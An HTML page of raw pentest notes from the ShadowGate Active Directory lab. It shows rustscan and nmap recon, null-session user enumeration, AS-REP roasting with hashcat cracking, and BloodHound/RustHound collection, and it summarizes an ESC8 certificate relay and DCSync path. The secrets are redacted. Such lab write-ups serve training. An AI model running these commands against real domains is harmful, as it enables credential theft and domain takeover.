@@ -1,0 +1,2041 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1">
+<title>ShadowGate raw notes — Manthan Bhatt</title>
+<meta name="description" content="Unedited engagement notes from the HackSmarter ShadowGate lab.">
+<link rel="icon" href="/favicon.svg">
+<script>try{var t=localStorage.getItem('theme');if(t==='dark'||(!t&&matchMedia('(prefers-color-scheme: dark)').matches))document.documentElement.classList.add('dark')}catch(e){}</script>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Serif:wght@600&family=IBM+Plex+Sans:wght@400;600&family=IBM+Plex+Mono:wght@400;500&display=swap" rel="stylesheet">
+<style>
+:root{--paper:#F5F4F0;--paper-dim:#ECEAE3;--ink:#14151A;--ink-soft:#4A4A47;--line:#C9C7BE;--stamp:#9C2B2B;--accent-muted:#6B6455}
+:root.dark{--paper:#1A1A18;--paper-dim:#232320;--ink:#EDEBE4;--ink-soft:#A8A69C;--line:#3A3935;--stamp:#D4645F;--accent-muted:#8C8778}
+*{box-sizing:border-box}body{margin:0;background:var(--paper);color:var(--ink);font-family:'IBM Plex Sans',sans-serif;line-height:1.6}
+.wrap{max-width:920px;margin:0 auto;padding:0 24px 64px}
+.top{display:flex;justify-content:space-between;padding:20px 0;border-bottom:1px solid var(--line);font-family:'IBM Plex Mono',monospace;font-size:12px;letter-spacing:.08em;text-transform:uppercase}
+.top a{color:var(--ink-soft);text-decoration:none}.top a:hover{color:var(--ink)}
+.banner{border-left:2px solid var(--stamp);background:var(--paper-dim);padding:14px 18px;margin:28px 0;font-size:14.5px;color:var(--ink-soft)}
+.banner b{font-family:'IBM Plex Mono',monospace;font-size:11px;letter-spacing:.1em;text-transform:uppercase;color:var(--stamp);display:block;margin-bottom:4px;font-weight:500}
+#out h1,#out h2{font-family:'IBM Plex Serif',serif;font-weight:600;border-top:1px solid var(--line);padding-top:22px;margin-top:36px}
+#out h3,#out h4{font-family:'IBM Plex Mono',monospace;font-size:14px;letter-spacing:.04em;margin-top:26px}
+#out p,#out li{color:var(--ink-soft);font-size:15px}
+#out code{font-family:'IBM Plex Mono',monospace;font-size:12.5px;background:var(--paper-dim);padding:1px 4px}
+#out pre{background:var(--paper-dim);border:1px solid var(--line);padding:12px 14px;overflow-x:auto;font-size:12px;line-height:1.5}
+#out pre code{background:none;padding:0}
+#out img{max-width:100%;border:1px solid var(--line);display:block;margin:14px 0}
+#out table{border-collapse:collapse;font-size:13.5px}#out td,#out th{border:1px solid var(--line);padding:6px 8px}
+</style></head><body><div class="wrap">
+<nav class="top"><a href="./">← ShadowGate case file</a><a href="/#writeups">Case files</a></nav>
+<div class="banner"><b>Raw notes</b>These are my unedited notes, written live during the engagement, including the ESC2/ESC3 dead end. Passwords, hashes, Kerberos keys and the krbtgt hash are redacted. The case file was written with the help of AI from these notes.</div>
+<div id="out"></div></div>
+<script type="text/markdown" id="md"># Target
+- Box / room: [ShadowGate](https://www.hacksmarter.org/courses/e7586073-d447-41db-8f8e-6bd22576556d/take)
+- IP / vhost: 10.1.122.165
+- Difficulty: Easy
+
+# Attack path (summary)
+1. Null session on SMB -> user list (12 users)
+2. AS-REP roast `jtrueblood` (pre-auth disabled) -> cracked with rockyou
+3. RustHound-CE: `jtrueblood` has `GenericWrite` on `bbrown` -> targeted Kerberoast -> cracked
+4. AD CS web enrollment over HTTP without EPA (ESC8) -> coerce DC01 with PetitPotam (as `bbrown`) -> relay to `/certsrv` -> `DC01$` certificate (`DomainController` template)
+5. `certipy auth` -> `DC01$` NT hash -> DCSync -> `krbtgt` NT hash (lab goal)
+
+## Creds / loot
+| Account | Secret | How | Section |
+| --- | --- | --- | --- |
+| `jtrueblood` | `[REDACTED]` | AS-REP roast + hashcat 18200 | AS-REP roasting |
+| `bbrown` | `[REDACTED]` | Targeted Kerberoast + hashcat 13100 | Lateral movement |
+| `bbrown` | NT `[REDACTED]` | `User` cert + `certipy auth` (dead end) | Dead end: ESC2 / ESC3 |
+| `DC01$` | NT `[REDACTED]` | ESC8 relay -> `dc01.pfx` -> `certipy auth` | Authenticate as DC01$ |
+| `krbtgt` | NT `[REDACTED]` | DCSync as `DC01$` | DCSync |
+| `Administrator` | NT `[REDACTED]` | DCSync as `DC01$` | DCSync |
+
+# Flags / proof
+- Goal: NTLM hash of `krbtgt` -> `[REDACTED]`
+
+# Recon
+## Port Scan
+```bash
+[manthan@manthanbhatt ~]$ rustscan --ulimit 5000 -a $target -- -sC -sV -Pn
+.----. .-. .-. .----..---.  .----. .---.   .--.  .-. .-.
+| {}  }| { } |{ {__ {_   _}{ {__  /  ___} / {} \ |  `| |
+| .-. \| {_} |.-._} } | |  .-._} }\     }/  /\  \| |\  |
+`-' `-'`-----'`----'  `-'  `----'  `---' `-'  `-'`-' `-'
+The Modern Day Port Scanner.
+________________________________________
+: http://discord.skerritt.blog         :
+: https://github.com/RustScan/RustScan :
+ --------------------------------------
+TreadStone was here 🚀
+
+[~] The config file is expected to be at "/home/manthan/.rustscan.toml"
+[~] Automatically increasing ulimit value to 5000.
+Open 10.1.122.165:53
+Open 10.1.122.165:80
+Open 10.1.122.165:88
+Open 10.1.122.165:135
+Open 10.1.122.165:139
+Open 10.1.122.165:389
+Open 10.1.122.165:445
+Open 10.1.122.165:464
+Open 10.1.122.165:593
+Open 10.1.122.165:636
+Open 10.1.122.165:3389
+Open 10.1.122.165:5985
+Open 10.1.122.165:9389
+[~] Starting Script(s)
+[>] Running script "nmap -vvv -p {{port}} -{{ipversion}} {{ip}} -sC -sV -Pn" on ip 10.1.122.165
+Depending on the complexity of the script, results may take some time to appear.
+[~] Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-19 16:25 +0530
+NSE: Loaded 159 scripts for scanning.
+NSE: Script Pre-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 16:25
+Completed NSE at 16:25, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 16:25
+Completed NSE at 16:25, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 16:25
+Completed NSE at 16:25, 0.00s elapsed
+mass_dns: Using DNS server 192.168.1.1
+mass_dns: Using DNS server 10.200.71.101
+Initiating Parallel DNS resolution of 1 host. at 16:25
+mass_dns: 1/1 [#: 2, OK: 0, NX: 1, DR: 0, SF: 0, TR: 3, SY: 0]
+Completed Parallel DNS resolution of 1 host. at 16:25, 2.50s elapsed
+Initiating Connect Scan at 16:25
+Scanning 10.1.122.165 [13 ports]
+Discovered open port 3389/tcp on 10.1.122.165
+Discovered open port 53/tcp on 10.1.122.165
+Completed Connect Scan at 16:25, 14.21s elapsed (13 total ports)
+Initiating Service scan at 16:25
+Scanning 2 services on 10.1.122.165
+Completed Service scan at 16:25, 6.64s elapsed (2 services on 1 host)
+NSE: Script scanning 10.1.122.165.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 16:25
+Completed NSE at 16:26, 8.76s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 16:26
+Completed NSE at 16:26, 0.92s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 16:26
+Completed NSE at 16:26, 0.00s elapsed
+Nmap scan report for 10.1.122.165
+Host is up, received user-set (0.27s latency).
+Scanned at 2026-12-19 16:25:38 IST for 31s
+
+PORT     STATE    SERVICE        REASON      VERSION
+53/tcp   open     domain         syn-ack     Simple DNS Plus
+80/tcp   filtered http           no-response
+88/tcp   filtered kerberos-sec   no-response
+135/tcp  filtered msrpc          no-response
+139/tcp  filtered netbios-ssn    no-response
+389/tcp  filtered ldap           no-response
+445/tcp  filtered microsoft-ds   no-response
+464/tcp  filtered kpasswd5       no-response
+593/tcp  filtered http-rpc-epmap no-response
+636/tcp  filtered ldapssl        no-response
+3389/tcp open     ms-wbt-server  syn-ack     Microsoft Terminal Services
+|_ssl-date: 2026-12-19T10:56:57+00:00; +48s from scanner time.
+| ssl-cert: Subject: commonName=DC01.shadow.gate
+| Issuer: commonName=DC01.shadow.gate
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2026-12-18T10:50:42
+| Not valid after:  2027-06-19T10:50:42
+| MD5:     7a7c b334 f831 3e06 b819 80d6 92b9 55bc
+| SHA-1:   cc33 39dc 35eb 2170 2899 6683 b9d8 9810 f2c6 be98
+| SHA-256: 1245 3966 c3c3 a703 0a4e 793c 192e 68e3 4fd5 a0f4 1ee0 d887 5fc7 d4cb 1c78 360f
+| -----BEGIN CERTIFICATE-----
+| MIIC5DCCAcygAwIBAgIQGne479p9Yp9Ahiy0mqGxijANBgkqhkiG9w0BAQsFADAb
+| MRkwFwYDVQQDExBEQzAxLnNoYWRvdy5nYXRlMB4XDTI2MTIxODEwNTA0MloXDTI3
+| MDYxOTEwNTA0MlowGzEZMBcGA1UEAxMQREMwMS5zaGFkb3cuZ2F0ZTCCASIwDQYJ
+| KoZIhvcNAQEBBQADggEPADCCAQoCggEBANdC8QJYd2z5SNvJzjcr8JcHhylM3r79
+| ndUNU6mVPaIoC6lLtbDYhajktyui3fsOoRonskV12dzENXctlnLM68GpSTM6IfBD
+| tFf91YKhOJ2tPsObbMhM2kbeTUoBphqtc6GSt6nV2YMuai2FG3MQuUR8eDvt5gBG
+| 2ScHPRKz872YlIsXtami76EpuQ40piRdjC2c/lC8Rs/aLDgs6Fdokl3siqTXtGCc
+| zs6enwC++3jFsPf8QhGTUt/+m1Azj5xKHCYdGlvJe4COiy5FJYUG44czjJCuVY+B
+| pQRqjFF3VSDgL5LwFmVyiGZStGzs7AjtYsKQgMpxbHVLuYQ2RRQ/+dkCAwEAAaMk
+| MCIwEwYDVR0lBAwwCgYIKwYBBQUHAwEwCwYDVR0PBAQDAgQwMA0GCSqGSIb3DQEB
+| CwUAA4IBAQCSGlQsjHw6C5n7jAnB2EYnszU1HF3DM/gQPGXXV26nwDiPBrlR/86D
+| qhw74KaSo46vDQbPKl4EEGvfsINJOdA+ibfrDF9PWDUVttKKDTUtTapJ7KQPvH3r
+| ZUTIOa2MHwXAlQHlXFbcBabLqXBzvpz42mpy1eYVy7reflIw5KRLuJYq27cyHtMv
+| 7g9tqW8ZtpBtk2wl12ymfVoexwcSjaMX41ESuP9CqtekjCCGv0TfCdCvJaDROa88
+| mY9vyECtoaZEu6qFIk707iF9j1ezVZlhLb6Q1T7xSc0+scgFUddSjVpOaj0o3C/U
+| 3HTTDgMw2diO4uZh1MhNbdqKfQZbsaHl
+|_-----END CERTIFICATE-----
+5985/tcp filtered wsman          no-response
+9389/tcp filtered adws           no-response
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+|_clock-skew: 47s
+
+NSE: Script Post-scanning.
+NSE: Starting runlevel 1 (of 3) scan.
+Initiating NSE at 16:26
+Completed NSE at 16:26, 0.00s elapsed
+NSE: Starting runlevel 2 (of 3) scan.
+Initiating NSE at 16:26
+Completed NSE at 16:26, 0.00s elapsed
+NSE: Starting runlevel 3 (of 3) scan.
+Initiating NSE at 16:26
+Completed NSE at 16:26, 0.00s elapsed
+Read data files from: /usr/bin/../share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 33.15 seconds
+
+[manthan@manthanbhatt ~]$ 
+```
+- Nmap showed only 53 and 3389 as open (the rest filtered), but I went ahead because SMB and LDAP answered nxc.
+
+## Web (port 80)
+- IIS default page only, nothing else found. Not used.
+![](img/01-iis-default.png)
+
+# Unauthenticated AD enumeration
+## Null session (SMB)
+- Checking for null/guest smb sessions
+```bash
+[manthan@manthanbhatt ShadowGate]$ nxc smb $target -u '' -p ''
+SMB         10.1.122.165    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:shadow.gate) (signing:False) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.1.122.165    445    DC01             [+] shadow.gate\: 
+[manthan@manthanbhatt ShadowGate]$ 
+```
+- Tried accessing shares but enumerating shares denied
+- Guest account is disabled
+- User enum using smb
+```bash
+[manthan@manthanbhatt ShadowGate]$ nxc smb $target -u '' -p '' --users
+SMB         10.1.122.165    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:shadow.gate) (signing:False) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.1.122.165    445    DC01             [+] shadow.gate\: 
+SMB         10.1.122.165    445    DC01             -Username-                    -Last PW Set-       -BadPW- -Description-                                               
+SMB         10.1.122.165    445    DC01             Administrator                 2026-01-11 11:33:05 0       Built-in account for administering the computer/domain 
+SMB         10.1.122.165    445    DC01             Guest                         <never>             0       Built-in account for guest access to the computer/domain 
+SMB         10.1.122.165    445    DC01             krbtgt                        2026-01-12 02:45:27 0       Key Distribution Center Service Account 
+SMB         10.1.122.165    445    DC01             ATHENA                        2026-03-04 15:23:19 0        
+SMB         10.1.122.165    445    DC01             mbrownlee                     2026-03-04 15:24:05 0        
+SMB         10.1.122.165    445    DC01             bbrown                        2026-01-15 14:24:07 0        
+SMB         10.1.122.165    445    DC01             jtrueblood                    2026-04-28 18:14:47 0        
+SMB         10.1.122.165    445    DC01             jsmith                        2026-03-04 15:26:29 0        
+SMB         10.1.122.165    445    DC01             clocke                        2026-03-04 15:24:32 0        
+SMB         10.1.122.165    445    DC01             tclarke                       2026-03-04 15:25:33 0        
+SMB         10.1.122.165    445    DC01             jbradford                     2026-03-04 15:24:59 0        
+SMB         10.1.122.165    445    DC01             amoss                         2026-03-04 15:25:52 0        
+SMB         10.1.122.165    445    DC01             [*] Enumerated 12 local users: SHADOW
+[manthan@manthanbhatt ShadowGate]$ 
+```
+
+- Make a username list from this & try for Null Auth.
+```bash
+Administrator
+Guest
+krbtgt
+ATHENA
+mbrownlee
+bbrown
+jtrueblood
+jsmith
+clocke
+tclarke
+jbradford
+amoss
+```
+- All failed.
+## AS-REP roasting
+- Let's check for account without kerberos protocol
+```bash
+[manthan@manthanbhatt ShadowGate]$ nxc ldap $target -u username.txt -p '' -k
+LDAP        10.1.122.165    389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:shadow.gate) (signing:None) (channel binding:Never) 
+LDAP        10.1.122.165    389    DC01             [-] shadow.gate\Administrator: KDC_ERR_PREAUTH_FAILED
+LDAP        10.1.122.165    389    DC01             [-] shadow.gate\Guest: KDC_ERR_CLIENT_REVOKED
+LDAP        10.1.122.165    389    DC01             [-] shadow.gate\krbtgt: KDC_ERR_CLIENT_REVOKED
+LDAP        10.1.122.165    389    DC01             [-] shadow.gate\ATHENA: KDC_ERR_PREAUTH_FAILED
+LDAP        10.1.122.165    389    DC01             [-] shadow.gate\mbrownlee: KDC_ERR_PREAUTH_FAILED
+LDAP        10.1.122.165    389    DC01             [-] shadow.gate\bbrown: KDC_ERR_PREAUTH_FAILED
+LDAP        10.1.122.165    389    DC01             [+] shadow.gate\jtrueblood account vulnerable to asreproast attack 
+LDAP        10.1.122.165    389    DC01             [-] shadow.gate\jsmith: KDC_ERR_PREAUTH_FAILED
+LDAP        10.1.122.165    389    DC01             [-] shadow.gate\clocke: KDC_ERR_PREAUTH_FAILED
+LDAP        10.1.122.165    389    DC01             [-] shadow.gate\tclarke: KDC_ERR_PREAUTH_FAILED
+LDAP        10.1.122.165    389    DC01             [-] shadow.gate\jbradford: KDC_ERR_PREAUTH_FAILED
+LDAP        10.1.122.165    389    DC01             [-] shadow.gate\amoss: KDC_ERR_PREAUTH_FAILED
+```
+- We got our victim `jtrueblood` is vulnerable to asreproast attack.
+```bash
+[manthan@manthanbhatt ShadowGate]$ nxc ldap $target -u 'jtrueblood' -p '' --asreproast jtrueblood_asreproast.txt
+LDAP        10.1.122.165    389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:shadow.gate) (signing:None) (channel binding:Never) 
+LDAP        10.1.122.165    389    DC01             $krb5asrep$[REDACTED]
+[manthan@manthanbhatt ShadowGate]$ 
+```
+
+- Cracking the hash
+```bash
+[manthan@manthanbhatt ShadowGate]$ hashcat -m 18200 jtrueblood_asreproast.txt --wordlist=/usr/share/wordlists/rockyou.txt 
+
+$krb5asrep$[REDACTED]
+```
+
+### Creds `jtrueblood`
+```bash
+jtrueblood:[REDACTED]
+```
+
+# Authenticated enumeration (as `jtrueblood`)
+## Shares
+- Creds are valid
+```bash
+[manthan@manthanbhatt ShadowGate]$ nxc smb $target -u 'jtrueblood' -p '[REDACTED]'
+SMB         10.1.122.165    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:shadow.gate) (signing:False) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.1.122.165    445    DC01             [+] shadow.gate\jtrueblood:[REDACTED] 
+[manthan@manthanbhatt ShadowGate]$ 
+```
+
+- Getting `shares` info using `jtrueblood`
+```bash
+[manthan@manthanbhatt ShadowGate]$ nxc smb $target -u 'jtrueblood' -p '[REDACTED]' --shares
+SMB         10.1.122.165    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:shadow.gate) (signing:False) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.1.122.165    445    DC01             [+] shadow.gate\jtrueblood:[REDACTED] 
+SMB         10.1.122.165    445    DC01             [*] Enumerated shares
+SMB         10.1.122.165    445    DC01             Share           Permissions            Remark
+SMB         10.1.122.165    445    DC01             -----           -----------            ------
+SMB         10.1.122.165    445    DC01             ADMIN$                                 Remote Admin
+SMB         10.1.122.165    445    DC01             C$                                     Default share
+SMB         10.1.122.165    445    DC01             CertEnroll      READ                   Active Directory Certificate Services share
+SMB         10.1.122.165    445    DC01             IPC$            READ                   Remote IPC
+SMB         10.1.122.165    445    DC01             NETLOGON        READ                   Logon server share 
+SMB         10.1.122.165    445    DC01             SYSVOL          READ                   Logon server share 
+[manthan@manthanbhatt ShadowGate]$ 
+```
+- `CertEnroll` seems interesting
+- It has read right, maybe we can later on use this share for uploading a weak cert.
+## Groups
+- Checking on the groups
+```bash
+[manthan@manthanbhatt ShadowGate]$ nxc ldap $target -u 'jtrueblood' -p '[REDACTED]' --groups
+LDAP        10.1.122.165    389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:shadow.gate) (signing:None) (channel binding:Never) 
+LDAP        10.1.122.165    389    DC01             [+] shadow.gate\jtrueblood:[REDACTED] 
+LDAP        10.1.122.165    389    DC01             -Group-                                  -Members- -Description-                                               
+LDAP        10.1.122.165    389    DC01             Administrators                           3         Administrators have complete and unrestricted access to the computer/domain
+LDAP        10.1.122.165    389    DC01             Users                                    3         Users are prevented from making accidental or intentional system-wide changes and can run most applications
+LDAP        10.1.122.165    389    DC01             Guests                                   2         Guests have the same access as members of the Users group by default, except for the Guest account which is further restricted
+LDAP        10.1.122.165    389    DC01             Print Operators                          0         Members can administer printers installed on domain controllers
+LDAP        10.1.122.165    389    DC01             Backup Operators                         0         Backup Operators can override security restrictions for the sole purpose of backing up or restoring files
+LDAP        10.1.122.165    389    DC01             Replicator                               0         Supports file replication in a domain
+LDAP        10.1.122.165    389    DC01             Remote Desktop Users                     0         Members in this group are granted the right to logon remotely
+LDAP        10.1.122.165    389    DC01             Network Configuration Operators          0         Members in this group can have some administrative privileges to manage configuration of networking features
+LDAP        10.1.122.165    389    DC01             Performance Monitor Users                0         Members of this group can access performance counter data locally and remotely
+LDAP        10.1.122.165    389    DC01             Performance Log Users                    0         Members of this group may schedule logging of performance counters, enable trace providers, and collect event traces both locally and via remote access to this computer
+LDAP        10.1.122.165    389    DC01             Distributed COM Users                    0         Members are allowed to launch, activate and use Distributed COM objects on this machine.
+LDAP        10.1.122.165    389    DC01             IIS_IUSRS                                0         Built-in group used by Internet Information Services.
+LDAP        10.1.122.165    389    DC01             Cryptographic Operators                  0         Members are authorized to perform cryptographic operations.
+LDAP        10.1.122.165    389    DC01             Event Log Readers                        0         Members of this group can read event logs from local machine
+LDAP        10.1.122.165    389    DC01             Certificate Service DCOM Access          1         Members of this group are allowed to connect to Certification Authorities in the enterprise
+LDAP        10.1.122.165    389    DC01             RDS Remote Access Servers                0         Servers in this group enable users of RemoteApp programs and personal virtual desktops access to these resources. In Internet-facing deployments, these servers are typically deployed in an edge network. This group needs to be populated on servers running RD Connection Broker. RD Gateway servers and RD Web Access servers used in the deployment need to be in this group.
+LDAP        10.1.122.165    389    DC01             RDS Endpoint Servers                     0         Servers in this group run virtual machines and host sessions where users RemoteApp programs and personal virtual desktops run. This group needs to be populated on servers running RD Connection Broker. RD Session Host servers and RD Virtualization Host servers used in the deployment need to be in this group.
+LDAP        10.1.122.165    389    DC01             RDS Management Servers                   0         Servers in this group can perform routine administrative actions on servers running Remote Desktop Services. This group needs to be populated on all servers in a Remote Desktop Services deployment. The servers running the RDS Central Management service must be included in this group.
+LDAP        10.1.122.165    389    DC01             Hyper-V Administrators                   0         Members of this group have complete and unrestricted access to all features of Hyper-V.
+LDAP        10.1.122.165    389    DC01             Access Control Assistance Operators      0         Members of this group can remotely query authorization attributes and permissions for resources on this computer.
+LDAP        10.1.122.165    389    DC01             Remote Management Users                  0         Members of this group can access WMI resources over management protocols (such as WS-Management via the Windows Remote Management service). This applies only to WMI namespaces that grant access to the user.
+LDAP        10.1.122.165    389    DC01             Storage Replica Administrators           0         Members of this group have complete and unrestricted access to all features of Storage Replica.
+LDAP        10.1.122.165    389    DC01             Domain Computers                         0         All workstations and servers joined to the domain
+LDAP        10.1.122.165    389    DC01             Domain Controllers                       0         All domain controllers in the domain
+LDAP        10.1.122.165    389    DC01             Schema Admins                            1         Designated administrators of the schema
+LDAP        10.1.122.165    389    DC01             Enterprise Admins                        1         Designated administrators of the enterprise
+LDAP        10.1.122.165    389    DC01             Cert Publishers                          1         Members of this group are permitted to publish certificates to the directory
+LDAP        10.1.122.165    389    DC01             Domain Admins                            1         Designated administrators of the domain
+LDAP        10.1.122.165    389    DC01             Domain Users                             0         All domain users
+LDAP        10.1.122.165    389    DC01             Domain Guests                            0         All domain guests
+LDAP        10.1.122.165    389    DC01             Group Policy Creator Owners              1         Members in this group can modify group policy for the domain
+LDAP        10.1.122.165    389    DC01             RAS and IAS Servers                      0         Servers in this group can access remote access properties of users
+LDAP        10.1.122.165    389    DC01             Server Operators                         0         Members can administer domain servers
+LDAP        10.1.122.165    389    DC01             Account Operators                        0         Members can administer domain user and group accounts
+LDAP        10.1.122.165    389    DC01             Pre-Windows 2000 Compatible Access       3         A backward compatibility group which allows read access on all users and groups in the domain
+LDAP        10.1.122.165    389    DC01             Incoming Forest Trust Builders           0         Members of this group can create incoming, one-way trusts to this forest
+LDAP        10.1.122.165    389    DC01             Windows Authorization Access Group       1         Members of this group have access to the computed tokenGroupsGlobalAndUniversal attribute on User objects
+LDAP        10.1.122.165    389    DC01             Terminal Server License Servers          0         Members of this group can update user accounts in Active Directory with information about license issuance, for the purpose of tracking and reporting TS Per User CAL usage
+LDAP        10.1.122.165    389    DC01             Allowed RODC Password Replication Group  0         Members in this group can have their passwords replicated to all read-only domain controllers in the domain
+LDAP        10.1.122.165    389    DC01             Denied RODC Password Replication Group   8         Members in this group cannot have their passwords replicated to any read-only domain controllers in the domain
+LDAP        10.1.122.165    389    DC01             Read-only Domain Controllers             0         Members of this group are Read-Only Domain Controllers in the domain
+LDAP        10.1.122.165    389    DC01             Enterprise Read-only Domain Controllers  0         Members of this group are Read-Only Domain Controllers in the enterprise
+LDAP        10.1.122.165    389    DC01             Cloneable Domain Controllers             0         Members of this group that are domain controllers may be cloned.
+LDAP        10.1.122.165    389    DC01             Protected Users                          0         Members of this group are afforded additional protections against authentication security threats. See http://go.microsoft.com/fwlink/?LinkId=298939 for more information.
+LDAP        10.1.122.165    389    DC01             Key Admins                               0         Members of this group can perform administrative actions on key objects within the domain.
+LDAP        10.1.122.165    389    DC01             Enterprise Key Admins                    0         Members of this group can perform administrative actions on key objects within the forest.
+LDAP        10.1.122.165    389    DC01             DnsAdmins                                0         DNS Administrators Group
+LDAP        10.1.122.165    389    DC01             DnsUpdateProxy                           0         DNS clients who are permitted to perform dynamic updates on behalf of some other clients (such as DHCP servers).
+LDAP        10.1.122.165    389    DC01             ADCS-Reader                              1         
+[manthan@manthanbhatt ShadowGate]$ 
+```
+
+## BloodHound
+- Time for bloodhound loot, should have done earlier
+```bash
+[manthan@manthanbhatt loot]$ nxc ldap $target -u 'jtrueblood' -p '[REDACTED]' --bloodhound -c All --dns-server $target
+LDAP        10.1.122.165    389    DC01             [*] Windows Server 2022 Build 20348 (name:DC01) (domain:shadow.gate) (signing:None) (channel binding:Never) 
+LDAP        10.1.122.165    389    DC01             [+] shadow.gate\jtrueblood:[REDACTED] 
+LDAP        10.1.122.165    389    DC01             Resolved collection methods: acl, adcs, container, dcom, group, localadmin, loggedon, objectprops, psremote, rdp, session, trusts
+LDAP        10.1.122.165    389    DC01             Excluded collection methods: 
+LDAP        10.1.122.165    389    DC01             Bloodhound data collection completed in 0M 56S
+LDAP        10.1.122.165    389    DC01             Collecting ADCS data (CertiHound)...
+LDAP        10.1.122.165    389    DC01             Found 0 certificate templates
+LDAP        10.1.122.165    389    DC01             Found 1 Enterprise CAs
+LDAP        10.1.122.165    389    DC01             Compressing output into /home/manthan/.nxc/logs/DC01_10.1.122.165_2026-12-19_171913_bloodhound.zip
+[manthan@manthanbhatt loot]$ 
+```
+- Confusing, loaded the loot in bloodhound but not seeing any nodes or anything.
+- Checked online, might be bad data. Trying with rusthound
+```bash
+[manthan@manthanbhatt ShadowGate]$ rusthound-ce -d shadow.gate -u jtrueblood@shadow.gate -p '[REDACTED]' -o ./loot/ -z
+---------------------------------------------------
+Initializing RustHound-CE at 17:28:56 on 12/19/26
+Version 2.5.53 powered by @g0h4n_0
+---------------------------------------------------
+
+[2026-12-19T11:58:56Z INFO  rusthound_ce::args] Verbosity level: Info
+[2026-12-19T11:58:56Z INFO  rusthound_ce::args] Collection method: All
+[2026-12-19T11:58:56Z INFO  rusthound_ce::args] Domain: "shadow.gate"
+[2026-12-19T11:58:56Z INFO  rusthound_ce::args] Username: Some("jtrueblood@shadow.gate")
+[2026-12-19T11:58:56Z INFO  rusthound_ce::args] Output path: "./loot/"
+[2026-12-19T11:58:56Z INFO  rusthound_ce::args] Transport: Ldap
+[2026-12-19T11:58:57Z INFO  rusthound_ce::transport::ldap] Connected to SHADOW.GATE Active Directory on LDAP!
+[2026-12-19T11:58:57Z INFO  rusthound_ce::transport::ldap] Ldap filter : (objectClass=*)
+[2026-12-19T11:59:07Z INFO  rusthound_ce::transport::ldap] All data collected for NamingContext CN=Schema,CN=Configuration,DC=shadow,DC=gate
+[2026-12-19T11:59:07Z INFO  rusthound_ce::transport::ldap] Ldap filter : (objectClass=*)
+[2026-12-19T11:59:09Z INFO  rusthound_ce::transport::ldap] All data collected for NamingContext DC=shadow,DC=gate
+[2026-12-19T11:59:09Z INFO  rusthound_ce::transport::ldap] Ldap filter : (objectClass=*)
+[2026-12-19T11:59:09Z INFO  rusthound_ce::transport::ldap] All data collected for NamingContext DC=DomainDnsZones,DC=shadow,DC=gate
+[2026-12-19T11:59:09Z INFO  rusthound_ce::transport::ldap] Ldap filter : (objectClass=*)
+[2026-12-19T11:59:09Z INFO  rusthound_ce::transport::ldap] All data collected for NamingContext DC=ForestDnsZones,DC=shadow,DC=gate
+[2026-12-19T11:59:09Z INFO  rusthound_ce::transport::ldap] Ldap filter : (objectClass=*)
+[2026-12-19T11:59:15Z INFO  rusthound_ce::transport::ldap] All data collected for NamingContext CN=Configuration,DC=shadow,DC=gate
+[2026-12-19T11:59:15Z INFO  rusthound_ce::api] Starting the Active Directory objects parsing...
+⢀ Parsing Active Directory objects: 47%                                               [2026-12-19T11:59:15Z INFO  rusthound_ce::objects::enterpriseca] Found 11 enabled certificate templates
+[2026-12-19T11:59:15Z INFO  rusthound_ce::api] Parsing Active Directory objects finished!
+[2026-12-19T11:59:15Z INFO  rusthound_ce::json::checker] Starting checker to replace some values...
+[2026-12-19T11:59:15Z INFO  rusthound_ce::json::checker] Checking and replacing some values finished!
+[2026-12-19T11:59:15Z INFO  rusthound_ce::modules::session] [sessions] 1 active target(s) after expiry/enabled filter
+[2026-12-19T11:59:20Z WARN  rusthound_ce::modules::session] [DC01.SHADOW.GATE] SRVSVC rc=5 ACCESS_DENIED (hardened / non-admin)
+[2026-12-19T11:59:20Z WARN  rusthound_ce::modules::session] [DC01.SHADOW.GATE] WKSSVC rc=5 (local admin required)
+[2026-12-19T11:59:20Z INFO  rusthound_ce::modules::session] [sessions] 0 session(s) enumerated in total across 1 host(s)
+[2026-12-19T11:59:20Z INFO  rusthound_ce::modules] Starting ESC8 web enrollment probe on 1 CA(s)...
+[2026-12-19T11:59:23Z WARN  rusthound_ce::modules::adcs::esc8] ESC8 detected on DC01.shadow.gate, Web Enrollment exposed over HTTP without EPA (NTLM relay possible on http://DC01.shadow.gate/certsrv/certfnsh.asp)
+[2026-12-19T11:59:35Z INFO  rusthound_ce::modules::gpo::sysvol] [gpo] collected directives from 1 GPO(s) on shadow.gate SYSVOL
+[2026-12-19T11:59:35Z INFO  rusthound_ce::modules] [gpo] mapping 1 GPO(s) to GPOChanges / UserRights
+[2026-12-19T11:59:35Z INFO  rusthound_ce::modules::localgroup] [localgroups] 1 active target(s) after expiry/enabled filter
+[2026-12-19T11:59:41Z INFO  rusthound_ce::modules::localgroup] [localgroups] 3 edge(s) across 1 host(s)
+[2026-12-19T11:59:41Z INFO  rusthound_ce::modules::webclient] [webclient] 1 active target(s) after expiry/enabled filter
+[2026-12-19T11:59:43Z INFO  rusthound_ce::modules::webclient] [webclient] WebClient running on 0/1 probed host(s)
